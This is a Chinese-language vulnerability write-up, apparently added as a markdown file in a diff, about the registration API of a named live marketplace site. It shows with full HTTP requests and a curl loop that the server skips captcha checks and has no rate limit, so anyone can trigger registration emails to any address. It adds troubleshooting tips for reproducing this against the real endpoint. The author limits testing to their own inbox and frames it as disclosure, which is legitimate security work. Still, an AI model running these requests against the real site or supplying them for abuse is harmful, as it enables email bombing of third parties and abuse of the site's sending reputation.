@@ -1,0 +1,71 @@
+# GPM (GlobalPiMarket) 注册接口验证码服务端零校验 + 无频控 → 任意邮箱批量触发注册邮件
+
+目标：apimainnet.globalpimarket.com（前端 globalpimarket.com）
+入口：POST https://apimainnet.globalpimarket.com/users/register
+
+## 前置条件
+- 无需任何认证 / Token / Cookie
+- 一个**可控收件邮箱**（临时邮箱即可，用于证明邮件真实投递）
+- 出口必须直连：`curl --noproxy '*'`，必要时 `--resolve <域名>:443:<源站IP>`；平台代理按 Host 分流会得到代理页/假阴性
+- 建议 `--http1.1`
+- 测完只用自控邮箱做量；**不要对真实用户邮箱批量轰炸**
+
+## 判据链（四步，全部走完才下结论）
+
+### 1) 让服务端自述必填字段清单
+```http
+POST /users/register HTTP/1.1
+Host: apimainnet.globalpimarket.com
+Content-Type: application/json
+Origin: https://globalpimarket.com
+
+{}
+```
+→ `HTTP/1.1 400`
+```json
+{"status":"error","message":"\"name\" is required. \"email\" is required. \"lenguaje\" is required"}
+```
+必填清单里**没有 captcha** ⇒ 前端那 6 位验证码不在服务端校验项内（前端 bundle 中仅为客户端比对 `if (f.captcha !== m)`）。
+
+### 2) 完全不带验证码提交
+```http
+POST /users/register HTTP/1.1
+Host: apimainnet.globalpimarket.com
+Content-Type: application/json
+
+{"name":"<测试名>","email":"<自控邮箱>","second_name":"<姓>","password":"<口令>","city":"Cordoba","state":"Cordoba","country":"AR","postal_code":"5000","lenguaje":"es"}
+```
+→ `HTTP/1.1 200`
+```json
+{"status":"ok","message":"Por favor, revisa tu email."}
+```
+
+### 3) 错误 / 空验证码对照（证明是真零校验，不是「不传就跳过」）
+- 加 `"captcha":"AAAAAA"` → 200，同体
+- 加 `"captcha":""` → 200，同体
+
+### 4) 频控探测（同一自控邮箱连发）
+```bash
+for i in 1 2 3 4 5; do
+  curl -sS --noproxy '*' --http1.1 -w ' [%{http_code} %{time_total}s]\n' \
+    -H 'Content-Type: application/json' \
+    -d '{"name":"Probe","email":"<自控邮箱>","second_name":"T","password":"Pr0be12345x","city":"Cordoba","state":"Cordoba","country":"AR","postal_code":"5000","lenguaje":"es"}' \
+    https://apimainnet.globalpimarket.com/users/register
+done
+```
+判据：5×200、耗时 0.6–0.9s、**无 429**；临时邮箱收件箱对应增加 5 封，逐封：
+- `From: Global Pi Market <info@globalpimarket.com>`
+- `Subject: Registro en Pi Global Market`
+- `Return-Path: <bounce+...@globalpimarket.com>`（Mailgun 代发，含 `X-Mailgun-Sending-Ip`）
+- 正文只有问候 +「请查收邮件继续」，**无 URL、无验证码、无 token**
+
+## 影响与诚实边界
+- **不创建账号**：注册前后 `GET /users/search` 的 `totalUsers` / `lastUser` 不变（本项目实测 267056 / id=267075 未动）——该接口只是发信前段。
+- 邮件正文无链接、无验证码、无 token ⇒ **不构成账号接管、不构成邮件内容伪造**。
+- 真实影响：任意未认证者可指定任意受害者邮箱、无冷却地批量触发该站官方注册通知邮件 → 邮件轰炸、发件域（info@globalpimarket.com / 其 Mailgun 域）信誉滥用，并使客户端反机器人控制整体失效。
+
+## 失败常见原因
+1. 走了平台/本机代理 → 404、代理页、TLS 重置：必须 `--noproxy '*'`（Python 用 `trust_env=False` + `proxies={}`）。
+2. 字段名写错：是 `lenguaje`（西语），不是 `language`；缺 name/email/lenguaje 任一个都 400。
+3. 只发一次没收到邮件就判否：Mailgun 有秒级延迟，用临时邮箱 API 轮询 30–60s，并检查垃圾箱。
+4. 站点改版换了 API 域名：先从前端 `/assets/*.js` 或 `/register` 页面 bundle 里 grep `users/register` 取当前基址，别写死。
